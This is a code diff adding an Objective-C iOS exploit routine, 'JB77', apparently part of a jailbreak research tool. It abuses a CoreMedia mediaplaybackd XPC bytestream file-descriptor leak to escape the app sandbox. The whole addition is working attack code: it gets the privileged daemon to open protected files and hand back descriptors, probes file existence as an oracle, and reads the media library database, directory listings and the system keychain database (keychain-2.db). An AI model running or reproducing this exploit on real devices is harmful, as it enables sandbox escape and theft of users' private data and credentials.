@@ -50520,3 +50520,495 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
         done(results);
     });
 }
+
+#pragma mark - JB77: CoreMedia bytestream fd leak via mediaplaybackd XPC (CVE-2026-112706)
+
+void iosurface_coremedia_fd_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        atomic_store(&g_isr_stop, false);
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        results[@"probe"] = @"JB77_coremedia_fd_leak";
+
+        log(@"JB77: CoreMedia bytestream fd leak — CVE-2026-112706");
+        log(@"JB77: Target: com.apple.coremedia.mediaplaybackd.bytestream.xpc");
+
+        // ── F0: Symbol resolution ──
+        log(@"JB77-F0: Resolving CoreMedia + XPC symbols...");
+
+        void *cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL);
+        if (!cm) {
+            log(@"JB77-F0: FAIL dlopen CoreMedia");
+            results[@"verdict"] = @"FAIL_DLOPEN";
+            done(results);
+            return;
+        }
+        log(@"JB77-F0: CoreMedia loaded OK");
+
+        typedef int (*fn_fig_basic)(uint32_t, uint64_t, void **);
+        typedef int (*fn_fig_begin)(void *);
+        typedef int (*fn_fig_comp)(void *, void **);
+        typedef int (*fn_fig_recip)(void *, void *, const char *, void **);
+        typedef int (*fn_fig_seturl)(void *, const char *, void *);
+
+        fn_fig_basic fBasic = (fn_fig_basic)dlsym(cm, "FigXPCCreateBasicMessage");
+        fn_fig_begin fBegin = (fn_fig_begin)dlsym(cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1");
+        fn_fig_comp fComp = (fn_fig_comp)dlsym(cm, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2");
+        fn_fig_recip fRecip = (fn_fig_recip)dlsym(cm, "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2");
+        fn_fig_seturl fSetURL = (fn_fig_seturl)dlsym(cm, "FigXPCMessageSetCFURL");
+
+        typedef void *(*fn_xconn_create)(const char *, void *, uint64_t);
+        typedef void (*fn_xset_eh)(void *, void (^)(void *));
+        typedef void (*fn_xresume)(void *);
+        typedef void (*fn_xsend_reply)(void *, void *, void *, void (^)(void *));
+        typedef void *(*fn_xget_val)(void *, const char *);
+        typedef uint64_t (*fn_xget_u64)(void *, const char *);
+        typedef void (*fn_xset_u64)(void *, const char *, uint64_t);
+        typedef int (*fn_xdup_fd)(void *, const char *);
+        typedef const void *(*fn_xget_data)(void *, const char *, size_t *);
+        typedef int64_t (*fn_xget_i64)(void *, const char *);
+        typedef void (*fn_xset_i64)(void *, const char *, int64_t);
+        typedef char *(*fn_xcopy_desc)(void *);
+        typedef void *(*fn_xget_type)(void *);
+        typedef const char *(*fn_xtype_name)(void *);
+        typedef void (*fn_xretain)(void *);
+        typedef void (*fn_xrelease)(void *);
+
+        fn_xconn_create xConnCreate = (fn_xconn_create)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+        fn_xset_eh xSetEH = (fn_xset_eh)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
+        fn_xresume xResume = (fn_xresume)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+        fn_xsend_reply xSendReply = (fn_xsend_reply)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
+        fn_xget_val xGetVal = (fn_xget_val)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_value");
+        fn_xget_u64 xGetU64 = (fn_xget_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_uint64");
+        fn_xset_u64 xSetU64 = (fn_xset_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
+        fn_xdup_fd xDupFd = (fn_xdup_fd)dlsym(RTLD_DEFAULT, "xpc_dictionary_dup_fd");
+        fn_xget_data xGetData = (fn_xget_data)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_data");
+        fn_xget_i64 xGetI64 = (fn_xget_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_int64");
+        fn_xset_i64 xSetI64 = (fn_xset_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_int64");
+        fn_xcopy_desc xDesc = (fn_xcopy_desc)dlsym(RTLD_DEFAULT, "xpc_copy_description");
+        fn_xget_type xGetType = (fn_xget_type)dlsym(RTLD_DEFAULT, "xpc_get_type");
+        fn_xtype_name xTypeName = (fn_xtype_name)dlsym(RTLD_DEFAULT, "xpc_type_get_name");
+        fn_xretain xRetain = (fn_xretain)dlsym(RTLD_DEFAULT, "xpc_retain");
+        fn_xrelease xRelease = (fn_xrelease)dlsym(RTLD_DEFAULT, "xpc_release");
+
+        int f0_resolved = 0;
+        int f0_missing = 0;
+        void *sym_ptrs[] = {
+            (void *)fBasic, (void *)fBegin, (void *)fComp, (void *)fRecip, (void *)fSetURL,
+            (void *)xConnCreate, (void *)xSetEH, (void *)xResume, (void *)xSendReply,
+            (void *)xGetVal, (void *)xGetU64, (void *)xSetU64, (void *)xDupFd,
+            (void *)xGetData, (void *)xGetI64, (void *)xSetI64, (void *)xDesc,
+            (void *)xGetType, (void *)xTypeName, (void *)xRetain, (void *)xRelease,
+        };
+        const char *sym_names[] = {
+            "FigXPCCreateBasicMessage", "FigMemoryOriginBegin", "FigMemoryOriginComplete",
+            "FigMemoryRecipientCreate", "FigXPCMessageSetCFURL",
+            "xpc_connection_create_mach_service", "xpc_connection_set_event_handler",
+            "xpc_connection_resume", "xpc_connection_send_message_with_reply",
+            "xpc_dictionary_get_value", "xpc_dictionary_get_uint64", "xpc_dictionary_set_uint64",
+            "xpc_dictionary_dup_fd", "xpc_dictionary_get_data", "xpc_dictionary_get_int64",
+            "xpc_dictionary_set_int64", "xpc_copy_description", "xpc_get_type",
+            "xpc_type_get_name", "xpc_retain", "xpc_release",
+        };
+        int sym_count = (int)(sizeof(sym_ptrs) / sizeof(sym_ptrs[0]));
+        for (int i = 0; i < sym_count; i++) {
+            if (sym_ptrs[i]) { f0_resolved++; }
+            else { f0_missing++; log([NSString stringWithFormat:@"JB77-F0: MISSING %s", sym_names[i]]); }
+        }
+        log([NSString stringWithFormat:@"JB77-F0: Symbols resolved=%d missing=%d", f0_resolved, f0_missing]);
+        results[@"f0_resolved"] = @(f0_resolved);
+        results[@"f0_missing"] = @(f0_missing);
+
+        if (!fBasic || !xConnCreate || !xSetEH || !xResume || !xSendReply || !xGetVal || !xRetain || !xRelease) {
+            log(@"JB77-F0: Critical symbols missing, cannot continue");
+            results[@"verdict"] = @"FAIL_SYMBOLS";
+            done(results);
+            return;
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── F1: XPC connection ──
+        log(@"JB77-F1: Connecting to mediaplaybackd.bytestream.xpc...");
+
+        void *conn = xConnCreate("com.apple.coremedia.mediaplaybackd.bytestream.xpc", NULL, 0);
+        if (!conn) {
+            log(@"JB77-F1: FAIL xpc_connection_create returned NULL");
+            results[@"verdict"] = @"FAIL_XPC_CONN";
+            done(results);
+            return;
+        }
+
+        __block NSString *ehEventType = @"none";
+        xSetEH(conn, ^(void *obj) {
+            if (!obj) return;
+            if (xGetType && xTypeName) {
+                void *t = xGetType(obj);
+                if (t) {
+                    const char *tn = xTypeName(t);
+                    if (tn) ehEventType = [NSString stringWithUTF8String:tn];
+                }
+            }
+        });
+        xResume(conn);
+        log(@"JB77-F1: Connection created and resumed");
+        results[@"f1_connected"] = @YES;
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── F2: Memory-origin handshake ──
+        log(@"JB77-F2: Starting memory-origin handshake...");
+
+        __block BOOL handshake_ok = NO;
+        int rp1_status = -1;
+        int rp2_status = -1;
+        int org_status = -1;
+
+        // .rp1 message
+        void *rp1Msg = NULL;
+        int rp1Cr = fBasic(0x2e727031, 0, &rp1Msg);
+        if (rp1Cr == 0 && rp1Msg) {
+            dispatch_semaphore_t sem1 = dispatch_semaphore_create(0);
+            __block void *r1 = NULL;
+            __block NSString *t1 = @"?";
+            xSendReply(conn, rp1Msg, NULL, ^(void *obj) {
+                if (!obj) { dispatch_semaphore_signal(sem1); return; }
+                if (xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) { const char *n = xTypeName(tp); if (n) t1 = [NSString stringWithUTF8String:n]; }
+                }
+                if ([t1 isEqualToString:@"dictionary"] || [t1 isEqualToString:@"error"]) {
+                    xRetain(obj);
+                    r1 = obj;
+                }
+                dispatch_semaphore_signal(sem1);
+            });
+            dispatch_semaphore_wait(sem1, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+            rp1_status = r1 ? 0 : -1;
+            log([NSString stringWithFormat:@"JB77-F2: .rp1 reply=%@", t1]);
+            xRelease(rp1Msg);
+
+            if (r1 && [t1 isEqualToString:@"dictionary"]) {
+                void *rp2Msg = NULL;
+                int rp2Cr = fBasic(0x2e727032, 0, &rp2Msg);
+                if (rp2Cr == 0 && rp2Msg && fRecip) {
+                    void *recip = NULL;
+                    int recipSt = fRecip(r1, rp2Msg, "mconf", &recip);
+                    dispatch_semaphore_t sem2 = dispatch_semaphore_create(0);
+                    __block void *r2 = NULL;
+                    __block NSString *t2 = @"?";
+                    xSendReply(conn, rp2Msg, NULL, ^(void *obj) {
+                        if (!obj) { dispatch_semaphore_signal(sem2); return; }
+                        if (xGetType && xTypeName) {
+                            void *tp = xGetType(obj);
+                            if (tp) { const char *n = xTypeName(tp); if (n) t2 = [NSString stringWithUTF8String:n]; }
+                        }
+                        if ([t2 isEqualToString:@"dictionary"] || [t2 isEqualToString:@"error"]) {
+                            xRetain(obj);
+                            r2 = obj;
+                        }
+                        dispatch_semaphore_signal(sem2);
+                    });
+                    dispatch_semaphore_wait(sem2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                    rp2_status = recipSt;
+                    log([NSString stringWithFormat:@"JB77-F2: .rp2 recipSt=%d reply=%@", recipSt, t2]);
+                    if (r2) xRelease(r2);
+                    xRelease(rp2Msg);
+                }
+                xRelease(r1);
+            } else if (r1) {
+                xRelease(r1);
+            }
+        } else {
+            log([NSString stringWithFormat:@"JB77-F2: .rp1 create failed st=%d", rp1Cr]);
+        }
+
+        // .org message
+        void *orgMsg = NULL;
+        int orgCr = fBasic(0x2e6f7267, 0, &orgMsg);
+        if (orgCr == 0 && orgMsg) {
+            int bgSt = fBegin ? fBegin(orgMsg) : -1;
+            dispatch_semaphore_t sem3 = dispatch_semaphore_create(0);
+            __block void *orReply = NULL;
+            __block NSString *orType = @"?";
+            xSendReply(conn, orgMsg, NULL, ^(void *obj) {
+                if (!obj) { dispatch_semaphore_signal(sem3); return; }
+                if (xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) { const char *n = xTypeName(tp); if (n) orType = [NSString stringWithUTF8String:n]; }
+                }
+                if ([orType isEqualToString:@"dictionary"] || [orType isEqualToString:@"error"]) {
+                    xRetain(obj);
+                    orReply = obj;
+                }
+                dispatch_semaphore_signal(sem3);
+            });
+            dispatch_semaphore_wait(sem3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+            org_status = bgSt;
+            log([NSString stringWithFormat:@"JB77-F2: .org beginSt=%d reply=%@", bgSt, orType]);
+
+            if (orReply && [orType isEqualToString:@"dictionary"] && fComp) {
+                void *origin = NULL;
+                int compSt = fComp(orReply, &origin);
+                log([NSString stringWithFormat:@"JB77-F2: .org completeSt=%d origin=%d", compSt, (origin != NULL)]);
+                handshake_ok = YES;
+            } else if (orReply) {
+                handshake_ok = YES;
+            }
+            if (orReply) xRelease(orReply);
+            xRelease(orgMsg);
+        } else {
+            log([NSString stringWithFormat:@"JB77-F2: .org create failed st=%d", orgCr]);
+        }
+
+        results[@"f2_rp1"] = @(rp1_status);
+        results[@"f2_rp2"] = @(rp2_status);
+        results[@"f2_org"] = @(org_status);
+        results[@"f2_handshake"] = @(handshake_ok);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── F3: Control check — direct open proves sandbox blocks ──
+        log(@"JB77-F3: Control check — direct open of protected paths...");
+
+        NSString *iTunesDir = @"/private/var/mobile/Media/iTunes_Control/iTunes";
+        NSArray *ctrlPaths = @[
+            [iTunesDir stringByAppendingPathComponent:@"MediaLibrary.sqlitedb"],
+            iTunesDir,
+        ];
+        int f3_denied = 0;
+        for (NSString *path in ctrlPaths) {
+            errno = 0;
+            int fd = open([path UTF8String], O_RDONLY);
+            if (fd >= 0) {
+                struct stat st;
+                fstat(fd, &st);
+                log([NSString stringWithFormat:@"JB77-F3: CTRL direct-open OK (unexpected!) path=%@ size=%lld", path, (long long)st.st_size]);
+                close(fd);
+            } else {
+                int e = errno;
+                log([NSString stringWithFormat:@"JB77-F3: CTRL DENIED errno=%d (%s) path=%@", e, strerror(e), path]);
+                f3_denied++;
+            }
+        }
+        results[@"f3_denied"] = @(f3_denied);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // ── F4: Curl probes — the main exploit chain ──
+        log(@"JB77-F4: Starting Curl probes via mediaplaybackd...");
+
+        __block int f4_streams = 0;
+        __block int f4_denied = 0;
+        __block int f4_fds = 0;
+        __block int f4_dirs = 0;
+        __block int f4_oracle = 0;
+
+        void (^jb77Probe)(NSString *, NSString *) = ^(NSString *tag, NSString *path) {
+            if (isr_stopped()) return;
+
+            CFURLRef cfURL = (__bridge CFURLRef)[NSURL fileURLWithPath:path];
+            void *msg = NULL;
+            int cr = fBasic(0x4375726c, 0, &msg);
+            if (cr != 0 || !msg) {
+                log([NSString stringWithFormat:@"JB77-F4: PROBE[%@] basic-msg failed cr=%d", tag, cr]);
+                return;
+            }
+
+            fSetURL(msg, "CreationURL", (void *)cfURL);
+            if (xSetU64) xSetU64(msg, "FileOpenOptions", 0);
+
+            dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+            __block void *rp = NULL;
+            __block NSString *rt = @"?";
+            xSendReply(conn, msg, NULL, ^(void *obj) {
+                if (!obj) { dispatch_semaphore_signal(sem); return; }
+                if (xGetType && xTypeName) {
+                    void *tp = xGetType(obj);
+                    if (tp) { const char *n = xTypeName(tp); if (n) rt = [NSString stringWithUTF8String:n]; }
+                }
+                if ([rt isEqualToString:@"dictionary"] || [rt isEqualToString:@"error"]) {
+                    xRetain(obj);
+                    rp = obj;
+                }
+                dispatch_semaphore_signal(sem);
+            });
+            long w = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+            xRelease(msg);
+
+            if (w != 0) {
+                log([NSString stringWithFormat:@"JB77-F4: PROBE[%@] timeout-8s", tag]);
+                return;
+            }
+            if (![rt isEqualToString:@"dictionary"] || !rp) {
+                log([NSString stringWithFormat:@"JB77-F4: PROBE[%@] type=%@", tag, rt]);
+                if (rp) xRelease(rp);
+                return;
+            }
+
+            void *details = xGetVal(rp, "ByteStreamDetails");
+            if (!details) {
+                int64_t err = xGetI64 ? xGetI64(rp, ".ErrorReturn") : 0;
+                log([NSString stringWithFormat:@"JB77-F4: DENIED[%@] err=%lld path=%@", tag, (long long)err, path]);
+                f4_denied++;
+                if (err == -12203 || err == -17913) {
+                    NSString *meaning = (err == -12203) ? @"EXISTS_forbidden" : @"NOT_FOUND";
+                    log([NSString stringWithFormat:@"JB77-F4: ORACLE[%@] err=%lld = %@", tag, (long long)err, meaning]);
+                    results[[NSString stringWithFormat:@"f4_oracle_%@", tag]] = @(err);
+                    f4_oracle++;
+                }
+                xRelease(rp);
+                return;
+            }
+
+            uint64_t oid = xGetU64 ? xGetU64(details, "ObjectID") : 0;
+            uint64_t entireLen = xGetU64 ? xGetU64(details, "EntireLength") : 0;
+            uint64_t serverPID = xGetU64 ? xGetU64(details, "ServerPID") : 0;
+            log([NSString stringWithFormat:@"JB77-F4: STREAM[%@] oid=%llu len=%llu pid=%llu path=%@", tag, oid, entireLen, serverPID, path]);
+            f4_streams++;
+
+            int fd = xDupFd ? xDupFd(details, "FileDescriptor") : -1;
+            if (fd >= 0) {
+                f4_fds++;
+                struct stat st;
+                int fst = fstat(fd, &st);
+
+                if (fst == 0 && (st.st_mode & 0170000) == 040000) {
+                    f4_dirs++;
+                    DIR *dp = fdopendir(fd);
+                    if (dp) {
+                        NSMutableArray *names = [NSMutableArray array];
+                        struct dirent *de;
+                        int count = 0;
+                        while ((de = readdir(dp)) && count < 120) {
+                            [names addObject:[NSString stringWithUTF8String:de->d_name]];
+                            count++;
+                        }
+                        closedir(dp);
+                        NSArray *sorted = [names sortedArrayUsingSelector:@selector(compare:)];
+                        log([NSString stringWithFormat:@"JB77-F4: DIR[%@] entries=%d list=%@", tag, count, [sorted componentsJoinedByString:@","]]);
+                        results[[NSString stringWithFormat:@"f4_dir_%@", tag]] = sorted;
+                    } else {
+                        close(fd);
+                    }
+                } else {
+                    uint8_t head[64];
+                    memset(head, 0, 64);
+                    ssize_t got = pread(fd, head, 64, 0);
+                    NSMutableString *hex = [NSMutableString string];
+                    for (ssize_t i = 0; i < got && i < 64; i++) {
+                        [hex appendFormat:@"%02x", head[i]];
+                    }
+                    int64_t size = (fst == 0) ? (int64_t)st.st_size : -1;
+                    uint32_t uid = (fst == 0) ? st.st_uid : 0;
+                    uint32_t mode = (fst == 0) ? st.st_mode : 0;
+                    log([NSString stringWithFormat:@"JB77-F4: STOLEN[%@] fd=%d size=%lld uid=%u mode=%o head64=%@", tag, fd, (long long)size, uid, mode, hex]);
+                    results[[NSString stringWithFormat:@"f4_stolen_%@_size", tag]] = @(size);
+                    results[[NSString stringWithFormat:@"f4_stolen_%@_head", tag]] = hex;
+                    close(fd);
+                }
+            } else {
+                log([NSString stringWithFormat:@"JB77-F4: STREAM[%@] no fd (dup_fd=%d)", tag, fd]);
+            }
+
+            // 'read' opcode — returns data on iOS <= 26.5
+            if (xSetI64) {
+                void *mR = NULL;
+                int rCr = fBasic(0x72656164, oid, &mR);
+                if (rCr == 0 && mR) {
+                    xSetI64(mR, "Offset", 0);
+                    xSetI64(mR, "Length", 64);
+                    dispatch_semaphore_t semR = dispatch_semaphore_create(0);
+                    __block void *rr = NULL;
+                    __block NSString *rrt = @"?";
+                    xSendReply(conn, mR, NULL, ^(void *obj) {
+                        if (!obj) { dispatch_semaphore_signal(semR); return; }
+                        if (xGetType && xTypeName) {
+                            void *tp = xGetType(obj);
+                            if (tp) { const char *n = xTypeName(tp); if (n) rrt = [NSString stringWithUTF8String:n]; }
+                        }
+                        if ([rrt isEqualToString:@"dictionary"] || [rrt isEqualToString:@"error"]) {
+                            xRetain(obj);
+                            rr = obj;
+                        }
+                        dispatch_semaphore_signal(semR);
+                    });
+                    dispatch_semaphore_wait(semR, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
+                    if ([rrt isEqualToString:@"dictionary"] && rr && xGetData) {
+                        size_t dlen = 0;
+                        const void *dp = xGetData(rr, "BasicDataPointer", &dlen);
+                        if (dp && dlen > 0) {
+                            const uint8_t *bp = (const uint8_t *)dp;
+                            NSMutableString *hex2 = [NSMutableString string];
+                            for (size_t i = 0; i < dlen && i < 64; i++) {
+                                [hex2 appendFormat:@"%02x", bp[i]];
+                            }
+                            int64_t nRead = xGetI64 ? xGetI64(rr, "NumBytesRead") : 0;
+                            log([NSString stringWithFormat:@"JB77-F4: READ[%@] n=%lld len=%zu head64=%@", tag, (long long)nRead, dlen, hex2]);
+                            results[[NSString stringWithFormat:@"f4_read_%@", tag]] = hex2;
+                        }
+                    }
+                    if (rr) xRelease(rr);
+                    xRelease(mR);
+                }
+            }
+
+            // 'doom' — close stream server-side
+            void *mD = NULL;
+            int dCr = fBasic(0x646f6f6d, oid, &mD);
+            if (dCr == 0 && mD) {
+                dispatch_semaphore_t semD = dispatch_semaphore_create(0);
+                __block void *rd = NULL;
+                xSendReply(conn, mD, NULL, ^(void *obj) {
+                    if (obj) { xRetain(obj); rd = obj; }
+                    dispatch_semaphore_signal(semD);
+                });
+                dispatch_semaphore_wait(semD, dispatch_time(DISPATCH_TIME_NOW, 4LL * NSEC_PER_SEC));
+                if (rd) xRelease(rd);
+                xRelease(mD);
+            }
+
+            xRelease(rp);
+        };
+
+        // Existence oracle probes
+        jb77Probe(@"oracle_real", @"/private/var/mobile/Media/iTunes_Control");
+        jb77Probe(@"oracle_fake", @"/private/var/mobile/Media/iTunes_Control/mconf_no_such_zzz");
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // Main chain: steal media-library database
+        jb77Probe(@"medialib", [iTunesDir stringByAppendingPathComponent:@"MediaLibrary.sqlitedb"]);
+        jb77Probe(@"medialib_wal", [iTunesDir stringByAppendingPathComponent:@"MediaLibrary.sqlitedb-wal"]);
+
+        // Directory enumeration
+        jb77Probe(@"itunes_dir", iTunesDir);
+
+        // Additional targets
+        jb77Probe(@"keychain_db", @"/private/var/Keychains/keychain-2.db");
+        jb77Probe(@"prefs_dir", @"/private/var/mobile/Library/Preferences");
+
+        results[@"f4_streams"] = @(f4_streams);
+        results[@"f4_denied"] = @(f4_denied);
+        results[@"f4_fds"] = @(f4_fds);
+        results[@"f4_dirs"] = @(f4_dirs);
+        results[@"f4_oracle"] = @(f4_oracle);
+
+        // ── Verdict ──
+        NSString *verdict;
+        if (f4_fds > 0) {
+            verdict = [NSString stringWithFormat:@"FD_LEAK_fd%d_stream%d_dir%d", f4_fds, f4_streams, f4_dirs];
+        } else if (f4_streams > 0) {
+            verdict = [NSString stringWithFormat:@"STREAM_NO_FD_stream%d", f4_streams];
+        } else if (f4_oracle > 0) {
+            verdict = [NSString stringWithFormat:@"ORACLE_ONLY_hits%d", f4_oracle];
+        } else if (handshake_ok) {
+            verdict = @"HANDSHAKE_OK_NO_LEAK";
+        } else {
+            verdict = @"NO_LEAK";
+        }
+        results[@"verdict"] = verdict;
+        log([NSString stringWithFormat:@"JB77: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB77-coremedia-checkpoint.json", results);
+        done(results);
+    });
+}
